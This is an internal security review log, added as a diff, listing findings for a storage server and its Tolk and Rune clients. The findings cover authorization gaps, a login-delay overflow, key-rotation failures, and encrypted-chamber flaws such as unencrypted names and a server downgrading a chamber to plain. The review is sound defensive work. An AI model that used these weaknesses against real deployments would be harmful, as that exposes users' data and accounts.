+#### R9-AUTHZ-2: Status keys are made and withdrawn by any account with the role ADMIN, with a Session; the documents say the Stone Administrator
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Owner decision
+- Where: StatusManager.administrator :120-124 (`getMemberRole() != ADMIN`), createKey :160, deleteKey :169; STATUS.md; SECURITY.md (changes of the stone are checked against the sealed mark)
+- What: An administrator by role who is not the Stone Administrator, or a stolen Session of one, makes a status key: a credential which does not expire, belongs to nobody and keeps reading the status after that account is demoted or deleted; the same account withdraws the keys of the Stone Administrator.
+- Reproduction: Not run.
+- To close it: `requireStoneAdministrator()` in createKey and deleteKey (the read stays with the role), or write the exception into STATUS.md and SECURITY.md.
+
+#### R9-AUTHZ-3: The login delay overflows and switches itself off when `eds.auth.delay.base.millis` is 8590 or more
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: LoginDelay.java :95-96 (`MAX_DOUBLINGS = 30`, "2^30 times the longest base is still a long"), :214-217; Settings.MAX_AUTH_DELAY_MILLIS = 60000
+- What: `toNanos(baseMillis) << min(doublings, 30)` is larger than a long from a base of 8590 ms (the setting allows up to 60000). The negative result goes through `Math.min(capNanos, ...)` and puts the next free moment in the past: after the free attempts and about 30 counted wrong passphrases of one name and source, every further wrong answer comes without a delay (with a base of 60000 from the 28th doubling).
+- Reproduction: Arithmetic only: 8589 ms stays positive at 30 doublings, 8590 does not.
+- To close it: Clamp before the shift (the cap when `doublings >= Long.numberOfLeadingZeros(baseNanos) - 1`); a test at the largest base.
+
+#### R9-AUTHZ-4: An invalidated account can be made a Trustee again, which defeats the rule of the last Trustee
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: ProcessMemberManager.invalidate :998-1030, addToCircle :505-524; ProcessTrusteeManager.addTrustee :117-119
+- What: `invalidate()` takes the account out of its Circles so that it never counts as "another Trustee", but nothing marks the account. A Circle Administrator adds it as ADMIN and leaves: the Circle is left with one Trustee whose keys nobody holds; its data is unreadable and counts against the ceiling until the Stone Administrator deletes the Circle.
+- Reproduction: Not run.
+- To close it: A sealed mark set by `invalidate()` and refused wherever a pending invitation is refused (a schema change: decide before go-live).
+
+#### R9-AUTHZ-5: Two inviters who replace the same expired invitation at the same moment leave one which cannot be accepted
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Accept (proposal)
+- Where: ProcessMemberManager.inviteLocked :299-302, :419-447; acceptance :1275-1292
+- What: The expired row is read and written again without a lock and inviters of different Circles share none: the second token wins, the row carries the grants of both Circles, and the acceptance fails on the first grant until the expiry or a rotation.
+- Reproduction: Not run; a narrow window.
+- To close it: `lockMemberIfThere` on the expired row and a read anew before it is replaced, or skip and delete a grant which does not open at the acceptance.
+
+#### R9-CRYPTO-2: A rotation of a Circle Secret which ends with an exception is offered again at every request of a Trustee, with no wait
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: RotationBean.rotate :133-149 (catch RuntimeException, ERROR with the stack, `finished`); `CircleRotations.retryLater` is called for the outcome MORE only (:166)
+- What: A lasting failure in `RotationManager.start` (a Trustee row which fails its seal, a damaged `external_key` or `circle_key`, neither of which a seal covers) makes every request of the Circle claim the advisory lock (up to 20 s on the request thread), start a job, lock the Circle row and write an ERROR with a stack trace; the rotation never starts and the old secret stays in use. A database writer causes it with one UPDATE. Visible only as the flood of ERROR lines (the held claim of PEER-2 is at least counted). Extends REV-N3.
+- Reproduction: Not run.
+- To close it: `retryLater` (or a shorter wait) in the RuntimeException branch, and the Circle in the status as an overdue claim is.
+
+#### R9-CRYPTO-3: The start sets up a first MasterKey on a database which is not empty, and commits it
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: MasterKeyManager.loadAtStartup :158-165 (`stored == null` -> `setupMasterKey`), :853-870; ManagementBean.loadMasterKey :316-342
+- What: When the `eds_masterkey` rows are gone (a partial restore, a database writer) and the stone starts with its usual source, it makes a new version 1 with a new salt and writes the seal manifest anew, without looking whether the stone has accounts or Circles (the request path refuses that, `claimStone`). The settings then fail their seals and the stone stays locked, but nothing rolls back: the new row and manifest are committed, the old row can no longer simply be put back, and the operator is pushed to `EDS_RESEAL_ON_START`, which blesses every row as it stands.
+- Reproduction: Not run.
+- To close it: In `loadAtStartup`, with no MasterKey row and `countMembers() != 0` or `countCircles() != 0`: stay locked with an ERROR and change nothing; mark the transaction for rollback whenever the start ends locked.
+
+#### R9-CRYPTO-4: In a MasterKey replacement the wait before rows are sealed with the new version (30 s) is shorter than the watch of the other stones (60 s): a stone which missed the message raises false integrity alarms
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: MasterKeyRotationBean.java :50 (`GRACE_MILLIS = MasterKey.DEFAULT_NEWER_DELAY_MILLIS`, 30000), :56 (`RETIRE_GRACE_MILLIS` 90000); MasterKeyRotationRunner.java :79 (`every = "1m"`); RowSeal.verify, MasterKey.lacksNewer
+- What: A stone which did not get the peers message loads the new version at its next minute tick only. Until then (up to about 30 s) every row the job has sealed anew fails on it: INTEGRITY_ERROR or a wrong passphrase, the row alarm, the counter. It heals at the tick; it is a false tamper alarm in the one procedure in which the operator is told to watch for them.
+- Reproduction: Not run; needs a lost or late notification.
+- To close it: A first wait longer than the watch (90 s, as the retire wait), or let the job see that the other stones have the version.
+
+#### R9-CRYPTO-5: A long transaction can write back values sealed with a MasterKey version which was retired meanwhile
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Accept (proposal)
+- Where: MasterKeyRotationManager.rewrapUnchecked :297-325, retire :430-447; MemberEntity, TrusteeEntity, InvitationEntity (no `@Version`, no `@DynamicUpdate`)
+- What: A request which loaded an entity before the job reached it and flushes it after `retire` writes all columns of its stale copy, the old-version salt, private key or Circle Secret among them, under a new row seal; they can then never be opened. It needs a transaction which lasts over the retire (90 s and more) and dirties a Member or Trustee row late; no such request was found. The same family as NEW-7.
+- Reproduction: Not run.
+- To close it: `@DynamicUpdate` or a version column on the entities which hold MasterKey-sealed values, or let `retire` take the row locks first.
+
+#### R9-CRYPTO-7: A MasterKey request can unlock a stone on an older version although the newest row is marked retired; the start refuses that
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: MasterKeyManager.java :196-202 (the start), :693-713 (the request); SECURITY.md :451, :453
+- What: "A stone which starts while the newest row is marked retired stays locked" holds for the start only. It needs the credential of the Stone Administrator and a database writer.
+- Reproduction: Not run.
+- To close it: The same check on the request path, or the sentence in SECURITY.md.
+
+#### R9-FEAT-1: The storage ceiling counts the parts of content only: any account fills the database around it with Circles, empty Data Objects and Trustee secrets
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Owner decision
+- Where: StorageCeiling.java; CommonDao.java :753-836 (`eds_data_parts` only); ProcessCircleManager.createCircle :118-203 (every Member, no count); ProcessTrusteeManager :198-263; ProcessDataManager :136-162
+- What: A standard account which repeats `createCircle` with a 32 KiB `circleKey` and a 64 KiB secret stores about 100 KiB a request outside `eds.data.max.total.size`; a WRITE Member does the same with empty Data Objects and folders, a Trustee with their own secret. Only the write places slow it; the ceiling reports room while the disk fills (see R6-BBOX-11, R8-FEAT-12). Not among the accepted limits of SECURITY.md.
+- Reproduction: Not run.
+- To close it: A limit of Circles per Member and per stone and of Data Objects per Circle, or count the sealed `circleKey` and secret bytes against the ceiling.
+
+#### R9-FEAT-2: The protection of a feature folder hangs on the unsealed `name` of its row
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: FeatureFolder.isFeatureFolder :61-67, isSwitchedOff :95; MetadataEntity.sealFields (the name is not in it); `circle_feature_folder_fk ON DELETE CASCADE`
+- What: Both tests ask `name.startsWith(".")` before they look at the sealed `eds_circle_features.folder_id`. A database writer renames the folder (the seal holds): a WRITE Member then adds, moves and renames Data Objects in it, deletes it when empty (the cascade removes the feature of the Circle, an act of an administrator), and the folder of a feature which is OFF can be listed. Extends REV4-1, which accepts unsealed names as "a Member sees the wrong name" only.
+- Reproduction: Not run.
+- To close it: Decide by `findCircleFeatureByFolder` for every folder under the root, or seal the name of a feature folder.
+
+#### R9-FEAT-3: `keep: age` does not count on the read paths of the Data API: an expired entry stays readable there (the part of R5-FEAT-3 which was not closed)
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: FetchDataManager.java :148, DownloadDataManager.java :155, MediaManager.downloadToken :109 (each asks `FeatureFolder.isSwitchedOff` only)
+- What: The feature API hides an entry past its age (`FeatureManager.expiry`, `FeatureDao.notExpired`), and FEATURES.md says it is shown "in no state of the feature". A READ Trustee who lists the root with `includeHidden` and the `.location` folder reads `track` entries older than the declared 24 hours through `/data`; they are deleted at the next add or listing of a feature which is ON, and never while it is READONLY. The row R5-FEAT-3 left the file on 2026-12-07 with this part open.
+- Reproduction: Not run.
+- To close it: In `FeatureFolder`, an entry past the age of its kind is "not found", as a switched-off feature is.
+
+#### R9-FEAT-4: Two small faults of the entry code: a replacement under `keep: member` keeps the old `about`, and a feature removed and switched on again while a write waits ends as an internal error
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: FeatureManager.java :416-424, :925-947 (`replace` never sets `aboutId`); :732-739 (`stillWritable` refreshes a row which may be gone; `pruneExpired` :1063-1066 compares the ids)
+- What: (a) A kind declared `keep: member` with `about`: a Member who writes about A and then about B keeps one entry with the new content which still says A, is removed with A, and whose closed check ran against B (no declaration which is shipped combines the two; see R8-FEAT-5). (b) `EntityNotFoundException` is not an EDSException, so the request ends as an unexpected failure in place of a 404; nothing is written.
+- Reproduction: Not run.
+- To close it: (a) set `aboutId` in `replace`, or refuse `member` with `about` in a declaration; (b) compare the id of the row found with the one read before.
+
+#### R9-HTTP-2: `eds.stream.max.downloads` and `eds.stream.max.uploads` are not held below the pool of connections, though the code and SECURITY.md say so
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: SettingManager.java :371-373 (0 to 1000, 0 = no limit); StreamLimit (class comment); WriteLimit.take; SECURITY.md, "Places of the streams"
+- What: With the limit set to 30 or to 0 by the Stone Administrator, five Members with six streams each make `running()` reach the budget (24 at a pool of 30): every write of the stone is answered 503 while the streams are held, and each stream holds a connection, so logins and reads starve too. "They hold at most 16 of the 30 connections" is true at the default only.
+- Reproduction: Not run.
+- Step done (ticket T8, 2026-12-11): Tolk shows the hint for `EDS_DB_POOL_SIZE` and the stream limits and flags a stream limit at or above the pool budget (`watch` while the pool is only assumed, `near` once stated); the stone does not report its pool size (a 2.1 follow-up).
+- To close it: Refuse a value above the budget of the pool less a reserve (and 0) in `SettingManager`, or clamp it in `Settings`.
+
+#### R9-DATA-2: The peers channel: a deaf LISTEN connection is never noticed, a body over 2 MiB is sent though every receiver drops it, and a stone which just started takes replayed messages within the clock skew
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Accept (proposal)
+- Where: PostgresPeers.java :211-220; Peers.java :406-428 (`pieces`), :461, :468, :537 (`sent < connectedAt`)
+- What: (a) On a half-open connection `getNotifications` times out for ever; the stone already hears its own `alive` every 5 s on the channel and does not use it as a heartbeat: it takes its peers for gone and misses SETTINGS, MASTERKEY and ACCESS until the socket fails. (b) The sender has no bound: a body over about 2.09 M Base64 characters goes out as hundreds of NOTIFYs which each receiver drops, the hole makes them run `gap()` (every socket client is closed), and the answer to the hello (`PRESENCE_ALL`, unbounded) can be too large again, every 5 s. (c) A new stone has no memory of sequences; a sender whose clock is ahead (up to 120 s is taken) can have its last messages replayed once by whoever can NOTIFY (every handler is checked against the database or cosmetic; `rotation-wait` holds a rotation back for an hour).
+- Reproduction: Not run.
+- To close it: (a) "own alive not heard for longer than the gone time" reconnects; (b) refuse or split at the sender and log; (c) an epoch or nonce of the hello in the answers.
+
+#### R9-TEST-2: `EdsAuthLimitTest.testFailuresAtTheSameMomentAllCount` fails on a machine of 8 cores: one of 20 wrong logins at the same moment is answered 503 where 401 is expected
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: eds-quarkus/src/test/java/net/haugr/eds/quarkus/EdsAuthLimitTest.java :65 (`CONCURRENT_ATTEMPTS = 20`), :160-180
+- What: Seen on 2026-12-10 in three runs (the eds-quarkus suite, the class alone, and the class alone on the tree before R9-AUTHZ-1), each time `expected: <401> but was: <503>` at :178. The test sends 20 wrong passphrases for one account at once and expects each to be counted; the places to check a passphrase (a share per source, by the number of processors) answer one of them as busy. Whether the count of failures is then right was not looked at; the test stops at the first 503. A first fix (ask a busy answer again, up to 30 times) was tried on 2026-12-10 and did **not** help: the test still met a 503 after 80 s, so the busy answer is not a passing shortage of places to check a passphrase, and its cause is not known (to look at: the wait for the lock of the account row when 20 transactions count on it at once, the lock timeout of 3 s, the write places). The fix was taken back; the test is as it was.
+- Reproduction: `./mvnw -o -Dstone -pl eds-core,eds-quarkus test -Dtest=EdsAuthLimitTest` on 8 cores.
+- To close it: Find which limit answers the 503 (the message of the answer and the log of the stone say it), then decide whether the test or the stone is wrong: 20 wrong logins for one account at the same moment must each be counted or be told to come again, and a login which is told to come again must get through.
+
+#### R9-HTTP-8: `TlsKeySelection` does not see `EDS_TLS_CERT` and `EDS_TLS_KEY` when they are given in a file of `quarkus.config.locations`, and its comment describes a rule the library does not have
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/java/net/haugr/eds/quarkus/TlsKeySelection.java (a `ConfigSourceFactory`; the comment "The factory sees the sources of lower priority only"); RUNNING.md :288-294 (`java -Dquarkus.config.locations=...`)
+- What: Found by the design review of R9-HTTP-1 (2026-12-10), with a probe on SmallRye Config 3.17.2: a `ConfigSourceFactory` is given a context of the plain sources and the profile sources only; a file named by `quarkus.config.locations` is itself made by a factory, so no factory sees its values, whatever its priority (the probe gave the same at priority 1 and 10000). The certificate given in the external file which RUNNING.md recommends is therefore not seen by the selection. The same blind spot is why R9-HTTP-1 can not be closed by a factory alone.
+- Reproduction: The probe of the reviewer; not run on a started stone.
+- To close it: With R9-HTTP-1: a check at the start which compares what the selection saw with the final configuration and refuses to start when they differ; correct the comment.
+
+#### R9-HTTP-9: The forced close of R9-HTTP-4 reaches the transport by the name of a library class: if that class is renamed in a later version, `abort()` takes the plain close silently and the stone is open to R9-HTTP-4 again
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: SocketEndpoint.SessionConnection.abort (reflection on `UndertowSession.forceClose` by class name, one WARN when it is missing)
+- What: The library offers no public way to end the transport of a session. The WARN is logged once; nothing fails a build when an upgrade of quarkus-http-websocket renames the class or the method. `EdsSocketAbortTest` fails on such an upgrade only when the flood test runs against the new library, which every gate does, so the gap is the time between a library upgrade and the next gate.
+- Reproduction: Not run.
+- To close it: Keep `EdsSocketAbortTest` in every gate (it is); on a library upgrade read the class again; an `EdsSocketAbortTest` assertion that the WARN is not in the log of the test stone.
+
+#### R9-HTTP-10: `SocketHub` schedules its timers on a timer which can reject after the shutdown (`RejectedExecutionException`) in the paths of `drop`, `refuse` and the abort
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: SocketHub.java, the `timer.schedule` calls
+- What: A close which happens while the hub shuts down schedules an abort on a timer which is stopped: the exception is thrown into the close path. The connection is gone with the stone anyway, so the effect is a stack trace in the log at shutdown. Found by R4 of R9-HTTP-4; the call existed before it.
+- Reproduction: Not run.
+- To close it: Catch the exception at the schedule and run the abort at once.
+
+#### R9-HTTP-6: An ACCESS message which is lost between two stones is never made up for, against SECURITY.md: the socket of a removed Trustee on the other stone keeps getting the entries of the Circle
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Fix if cheap
+- Where: SocketHub.java :590 (`onGone` clears the presence only), :804-808; Peers.java :448-454 (messages dropped for a clock skew over 120 s), :546-549; PostgresPeers.java :108-120, :210-216 (`close()` drops what waits to be sent)
+- What: SECURITY.md says "a stone which misses the message still ends the access at its next check, which reads the database". A check happens only when a version is raised, which only a message does; a miss heals only when a hole in the sender's numbers is seen. None is seen when the sending stone stops with the NOTIFY still queued, when its database connection was down for over 15 s (the others forget it and take any higher number afterwards), or when the clocks differ by more than 120 s (every message is dropped with one WARN a minute). The socket of the Member on the other stone then keeps getting ADDED and CHANGED entries (clear content for a room) and signals until the Session ends or another change touches the Circle or the Member. REST and the socket's own requests are refused; only the push leaks.
+- Reproduction: Not run.
+- To close it: In `onGone` and when messages are dropped for the skew: raise the version of everyone and run `checkAll()`; send what waits at a stop; check joined connections from time to time.
+
+#### R9-AUTHZ-6: Small items of the account code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: ProcessMemberManager.java :143-146, :1010-1014, :1047-1052; AbstractManager.java :413-414
+- What: (a) "Not the passphrase the account was made with" compares the bytes, PBKDF2 sees the NFKC form: a passphrase which differs only in its Unicode form passes and is the same key (found by two reviewers; SECURITY.md :173). (b) INVALIDATE and the delete of the own account only refresh after the lock, where UPDATE, REKEY and RECOVER refuse when the passphrase changed meanwhile. (c) The removal of an expired Session is followed by a throw, so it is always rolled back; the hourly sweep removes the row.
+- Reproduction: Not run.
+- To close it: (a) compare the normalised forms; (b) `lockAndRereadMember` and refuse on false; (c) drop the line or remove in a transaction of its own.
+
+#### R9-CRYPTO-6: Small items of the key code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: MasterKeyRotationManager.seal :468-491, anewTrustee :527-536; MasterKey.java :554-569, :956-961; DataStreams.java :168, :256-285, :308-322; CircleRotations.offer :129
+- What: (a) `seal()` catches only CryptoException: a Trustee row with `previous_circle_key` set and `previous_key_id` NULL (neither is sealed) throws a NullPointerException which stops the whole rewrap batch at the same row each run, against "one bad row doesn't keep the job from the rest" (a facet of R2-DATA-8). (b) `retire()` answers true from its first check even when the swap removed nothing. (c) `startUnauthenticatedRead` takes `last == 0` as "never", but `System.nanoTime()` may be 0 or negative. (d) The writing side of a stream never checks the count of chunks against 2^32 (256 TiB at 64 KiB; the unknown-length path has no bound). (e) A range read which ends before the last chunk does not see a cut at a chunk border (it is in the nature of the format, and not in SECURITY.md). (f) `offer()` runs the claim of the database on the thread of the request (up to 20 s), where its Javadoc says the request is not held up.
+- Reproduction: Not run.
+- To close it: Each is a line or a sentence.
+
+#### R9-FEAT-5: Small items of the Circle, data and feature code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: ProcessTrusteeManager.java :302-323; ProcessCircleManager.updateCircle :243-291; ProcessDataManager.java :268-289; FetchDataManager (root listing); FeatureManager.java :230-233, :264-267
+- What: (a) `chamberVersion` reads `JsonNumber.intValue()`: 4294967298 and 2.9 are read as 2, a value a client reads otherwise can pass the compare-and-set. (b) `updateCircle` with a `circleKey` goes round the version check of `setSecrets`, so the key version can go down (E2E.md promises it only rises). (c) The comment "Even the last administrator may leave" is stale: the code and SECURITY.md refuse it. (d) DELETE does not refuse the id of a thumbnail as UPDATE, COPY, MOVE and upload do. (e) A root listing with `includeHidden` shows the folder of a feature which is OFF. (f) `enterWrite()` runs before `onlyStoneAdministrator()`, so one who is refused took a write place first.
+- Reproduction: Not run.
+- To close it: Each is a line.
+
+#### R9-HTTP-3: Small items of the HTTP layer
+
+- Severity: Info; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Fix if cheap
+- Where: eds-quarkus/pom.xml (quarkus-rest-jackson, no `StreamReadConstraints`); the `@NotNull` request parameters of the services; ByteRange.parse; UploadDataManager.rolledBack / rootMessage; RateFloor.nanosLeft
+- What: (a) A String field of a request is probably capped at Jackson's 20,000,000 characters: with `eds.data.max.inline.size` above about 15 MiB an entry content is received whole and answered with a bare 400 (not confirmed: the default of Quarkus was not read). (b) A body of `null` or no body on an RPC endpoint is probably answered by the framework's own constraint answer, which names the Java method (a facet of HTTP4-7). (c) `ByteRange` takes a sign (`bytes=+5-+9` is served; `bytes=--5` and `bytes=-0` are 416 where the comment says "ignored"). (d) A failed upload whose cause is neither SQL, EDS nor JCE answers with the text of the cause, against "Errors tell nothing of their cause". (e) The pace floor of a download has no cap on the credit earned: after 1 GB in ten seconds a client may be silent for hours but for the 60 s of a write, so it holds its place until the transaction timeout (SECURITY.md accepts the floor as a cost, not a protection).
+- Reproduction: (c) and (d) read in the code; (a) and (b) not confirmed.
+- To close it: (a) set the constraint to match `BodyCounter.limit`; (b) a mapper for ConstraintViolationException; (c) digits only; (d) a fixed text and a reference; (e) cap the credit.
+
+#### R9-DATA-3: Reads and bulk statements over sealed columns which do not check a seal, and small items of the persistence code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: MemberEntity.java :70 (`member.removeExpiredInvitations`); TrusteeEntity.java :98-117; FeatureDao.findEntriesOlderThan; ManagementBean.java :292-295; SchemaManager.java :316; StartupBean.initializeSettings; DataTypeEntity `type.findByName`; CommonDao.java :1363 (REVIEW.md R4-8); FeatureManager.refuseClosedBelow (R4-10); eds-schema.sql :220 (R4-11)
+- What: (a) The sweep deletes by the sealed `invitation_expire` without loading the row: a database writer who sets the column on an account has the stone delete it (the same as a delete by hand). (b) The "last Trustee" and "last Administrator" queries use `not exists` over Trustee rows which are not verified. (c) Entries are pruned by the unsealed `added`; `next_position` is unsealed. (d) `SettingsSharing.changed()` runs for every settings request, reads too, so each read makes every peer load the settings. (e) A database migrated past this build while it waited for the schema lock is reported as "upgrade failed", not "database is newer". (f) An unverified `eds.is.ready` row is copied into memory before the MasterKey is loaded. (g) `type.findByName` uses the `lower()` of the database, the unique constraint is case-sensitive. From REVIEW.md 9.3, never rows: (h) `findMemberOfHighestPasswordCost` runs under `withoutCheck`, a later eager association in that window would load unchecked (R4-8); (i) `refuseClosedBelow` walks the subtree a second time while the Circle row is locked (R4-10); (j) `eds_members.invited_by` has no index (R4-11).
+- Reproduction: Not run.
+- To close it: No authority is gained by any of them; each is a note or a line.
+
+#### R9-HTTP-7: Small items of the socket and the transport layer
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: TlsCertificateCheck.java :53-64; BodyReceiver.java :386-392; SocketHub.java :250, :314-330, :1290-1296; SanitizerSchedule
+- What: (a) The certificate check reads the kind of the public key of the first PEM certificate only: not `notAfter` or `notBefore`, and not the p12 and jks stores which `SecureTransport.KEY_STORES` takes. A stone with an expired certificate starts without a word, and HSTS (a year) then keeps the browsers out (see R6-HTTP-14). (b) `Pending.release()` (`give = taken; taken = 0`) can run from the exception handler of the request and from the end handler at once and give the same bytes back twice; the pool is then counted too low until `BodyGate.give` throws in an end handler (plausible: a reset exactly as a worker ends the answer). (c) `scheduleAtFixedRate(this::closeExpired, ...)` stops for good if one run throws (no path which throws was found). (d) A connection evicted from the pre-AUTH places between its `admit` and its `clients.put` is not closed until the 5 s timer. (e) The account name of an identity is taken at AUTH: presence and signals carry the old name after a rename. (f) The sanitizer schedule has no `concurrentExecution = SKIP` (on H2 a run over an hour would overlap; R6-DATA-12).
+- Reproduction: Not run.
+- To close it: (a) `checkValidity()`, a warning within 30 days of the end, the same in a health check; (b) an AtomicLong and `getAndSet(0)`; (c) a try around the body; the others a line each.
+
+#### R9-E2E-1: Tolk does not encrypt the names of files and folders in a chamber, and neither client sends a Name Key
+
+- Severity: High; read in the code again by the coordinator
+- Scope: Chambers; relevance: Tolk improvements (T9) and Rune
+- Where: eds-cli/internal/commands/transfer.go :120 (`AddData{DataName: dest.name}`), files.go :142, :199, :387-402; service/files.go :19-44, :139; tui/io.go, filespane.go :164; eds-cli/internal/e2e (no function for a name); eds-quarkus/src/main/webui/src/e2e/names.ts (`protectName`, `revealName`); no `nameKey` in webui/src or eds-cli
+- What: E2E.md ("Names"), SECURITY.md :58 and TOLK.md :342 say a client encrypts the name in a chamber and sends a Name Key, so the stone sees ciphertext. Rune encrypts; Tolk has no code for it: `tolk send "tax return 2026.pdf" work:Vault` stores the name readable by the stone and in a dump of the database. The other way round, a file Rune wrote shows in `tolk ls` under its Base64url ciphertext and can not be addressed by its name. No client sends a Name Key, so the stone's check of a name which exists already does nothing in a chamber (two files of one name in one folder). Found by four reviewers; the Tolk reviewer showed it on the fake stone (the entry is found under the plain name, the content starts with `EDSE`). NAMES-CHAMBER-1 knew only that Tolk checks fewer name rules.
+- Reproduction: `tolk room new --chamber`, `tolk send <file>`, read `eds_metadata.name`.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). So the fix on Tolk's side is not to port the name encryption but to keep Tolk out: it shows a chamber as one and refuses to read or write in it. The Name Key is then Rune's alone to build, or to take out of E2E.md. Owner (2026-12-11): this row belongs to the Tolk improvements (T9); the state of end-to-end support in Tolk is that there is none, Tolk refuses a chamber.
+- Step done (tickets T1 and T2, 2026-12-11): Tolk refuses the files of a chamber with exit 7 (fail closed, a fresh read of the room's row at each destination), refuses chat, entries, calendar, plan, location and member changes in a chamber, and its chamber code (`internal/e2e`, device memory, `tolk key`, `room new --chamber`) is deleted; what is left is the part in Rune and the stone, and Tolk's end-to-end design (T9).
+- To close it: Tolk: refuse every file act in a chamber (send, get, ls of names, mkdir, rename, mv, cp, the TUI too) with a line which says to use Rune, and take the chamber code out of Tolk or park it, until end-to-end encryption in Tolk has a design. Rune: send the Name Key with a vector in `vectors.json`, or take the Name Key out of E2E.md and SECURITY.md. The documents: E2E.md, SECURITY.md :58 and TOLK.md :342 no longer say that Tolk encrypts names.
+
+#### R9-E2E-2: The removal of a member often leaves the key of a chamber unchanged, without a word: always in Tolk's TUI, in several cases in Tolk's CLI and in Rune
+
+- Severity: High; read in the code again by the coordinator
+- Scope: Chambers; relevance: Fix first (Rune)
+- Where: eds-cli/internal/tui/rooms.go :395-404 (`removeMember` calls `RemoveTrustee` only); commands/rooms.go :663-673 (the one caller of `ChangeKey`, only for `KindReady`); eds-quarkus/src/main/webui/src/account.ts :288-299 (`removeMember`), e2e/rooms.ts :358-378 (`changeKey`)
+- What: TOLK.md and E2E.md say a removal changes the key. It does not when: the removal is done in `tolk chat` (never); the device which removes is locked, waiting or behind, or is the Stone Administrator who is not a member (both clients: no key change and no note); the member leaves by themselves, or the account is deleted (Rune); the key change fails after the removal went through (both: the member is gone from the list and no command or button does the change later). The one who left keeps the key in force and, with the stone or a copy of its database, reads what is written afterwards, which is the adversary a chamber is for. Nothing records that a change is owed, and no other administrator's client takes it up.
+- Reproduction: Remove a member of a chamber in `tolk chat`; the version of `circleKey` is as before.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). Tolk's part of this row closes when Tolk no longer removes members of a chamber (or no longer administers rooms at all). Rune's part stays as written.
+- Step done (tickets T1 and T2, 2026-12-11): Tolk refuses the files of a chamber with exit 7 (fail closed, a fresh read of the room's row at each destination), refuses chat, entries, calendar, plan, location and member changes in a chamber, and its chamber code (`internal/e2e`, device memory, `tolk key`, `room new --chamber`) is deleted; Tolk can no longer change a chamber's members; what is left is Rune. Ticket T3, 2026-12-11: the words "always in Tolk's TUI" are closed with the TUI.
+- To close it: One function "remove and change the key" in each client, used by every front end, which changes the key first (the remaining members, an empty secret for the one removed) and then removes; refuse or warn when this device can not change the key; an explicit "change the key" (`tolk key rotate --room`, a button for administrators); a client of an administrator which is ready changes the key when it sees that the set of Trustees shrank.
+
+#### R9-E2E-3: A stone which lies turns a chamber into a plain room on a device which has not seen it yet, and the member writes in clear
+
+- Severity: High; read in the code again by the coordinator
+- Scope: Chambers; relevance: Owner decision
+- Where: eds-quarkus/src/main/webui/src/e2e/rooms.ts :86-92 (`open`: no `circleKey` -> `stripped` only if `knownChambers` has it, else PLAIN), :175-178 (`protect` returns the plain bytes for a room); eds-cli/internal/service/chamber.go :309-334 (the same; a 403 or 404 for the Circle is taken as "it is a room"); service/device.go :78-108
+- What: Both clients learn that a room is a chamber from the `circleKey` the stone answers. The guard ("stripped") works only where the device remembers the chamber: not in a new browser profile, a private window, after the site data was cleared, with a new Tolk configuration, or in Tolk as long as the device has no account key (nothing is kept then, where Rune keeps the list in any case). A stone which leaves the mark out gets the content in clear. Tolk's device memory is also lost in silence (a file which is missing, cut or fails its check "starts anew") and is written whole through one fixed temporary name without a lock, so a long-running TUI overwrites what `tolk key accept` stored. Neither SECURITY.md ("What a chamber protects against", :67-84, which ends "The claims stop at what the table says") nor E2E.md names this.
+- Reproduction: Not run. A stone answering `getCircleById` without `circleKey` to a browser profile which never opened the chamber.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). Tolk's part closes with R9-E2E-1; but a Tolk which treats what the stone calls a plain room as one still uploads in clear into a chamber the stone hides, so "Tolk refuses chambers" needs the same answer to "how does a device know".  Rune's part stays. Owner (2026-12-11): this is becoming critical: there must be a clear distinction whether end-to-end encryption applies from the creation of a Circle, and it can not change once set. That is the flag of R9-E2E-6, now raised to High; the flag is the stone's own answer, so against a stone which lies it still needs something the client holds from elsewhere (the invitation, the creator, a second device).
